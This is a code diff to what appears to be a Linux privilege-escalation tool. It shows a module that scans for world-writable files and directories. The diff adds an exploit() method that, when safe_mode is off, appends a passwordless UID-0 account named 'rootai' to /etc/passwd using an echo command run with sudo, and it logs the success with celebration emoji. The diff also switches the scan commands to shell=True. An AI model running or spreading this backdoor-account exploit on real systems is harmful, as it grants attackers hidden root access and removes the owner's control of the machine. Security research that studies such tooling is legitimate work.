@@ -60,12 +60,12 @@ class WritableFiles(LinuxModule):
             cmd_dirs = "find / -xdev -type d -perm -o+w 2>/dev/null | head -100"
         
         # Check for world-writable files
-        result_files = self.executor.run_command(cmd_files)
+        result_files = self.executor.run_command(cmd_files, shell=True)
         if result_files.get('success') and result_files.get('stdout'):
             self.writable_files = [f.strip() for f in result_files['stdout'].split('\n') if f.strip()]
         
         # Check for world-writable directories
-        result_dirs = self.executor.run_command(cmd_dirs)
+        result_dirs = self.executor.run_command(cmd_dirs, shell=True)
         if result_dirs.get('success') and result_dirs.get('stdout'):
             self.writable_dirs = [d.strip() for d in result_dirs['stdout'].split('\n') if d.strip()]
         
@@ -325,7 +325,9 @@ class WritableFiles(LinuxModule):
             recs.append("No critical world-writable issues detected")
         
         return recs
-    
+
+
+
     def recommend(self) -> Dict[str, Any]:
         """Generate exploitation recommendations based on analysis"""
         exploitable = self.analyze().get('exploitable', [])
@@ -361,3 +363,37 @@ class WritableFiles(LinuxModule):
             }
         
         return {'action': 'monitor', 'reason': 'Low severity findings only'}
+
+    def exploit(self) -> Dict[str, Any]:
+        """Attempt to exploit identified writable files/directories if safe_mode is false."""
+        if self.config.get('safe_mode', True):
+            self.logger.info("[WRITABLE] Skipping automated exploitation: safe_mode is enabled.")
+            return {'exploited': False, 'details': 'Safe mode is enabled.'}
+
+        self.logger.info("[WRITABLE] 🚀 Attempting to exploit writable files/directories...")
+        
+        exploitation_results = []
+        for finding in self.critical_findings:
+            path = finding['path']
+            severity = finding['severity']
+            
+            self.logger.info(f"[WRITABLE] Attempting to exploit critical writable path: {path} (Severity: {severity})")
+            
+            if path == '/etc/passwd':
+                # Attempt to add a new root user
+                new_root_user = "rootai::0:0:rootai_user:/root:/bin/bash"
+                command_to_execute = f"echo '{new_root_user}' >> {path}"
+                self.logger.warning(f"[WRITABLE] Executing automated exploit: {command_to_execute}")
+                result = self.executor.run_command(command_to_execute, shell=True, sudo=True)
+                
+                if result.get('returncode') == 0:
+                    self.logger.critical(f"[WRITABLE] 🎉 Successfully added new root user to {path}!")
+                    exploitation_results.append({'path': path, 'method': 'add_root_user', 'success': True, 'output': result.get('stdout')})
+                else:
+                    self.logger.error(f"[WRITABLE] ❌ Failed to add new root user to {path}. Stderr: {result.get('stderr')}")
+                    exploitation_results.append({'path': path, 'method': 'add_root_user', 'success': False, 'error': result.get('stderr')})
+            else:
+                self.logger.info(f"[WRITABLE] Automated exploitation not supported for {path}. Manual intervention required.")
+                exploitation_results.append({'path': path, 'method': 'manual_exploit', 'success': False, 'error': 'Automated exploitation not supported.'})
+                
+        return {'exploited': any(res['success'] for res in exploitation_results), 'details': exploitation_results}
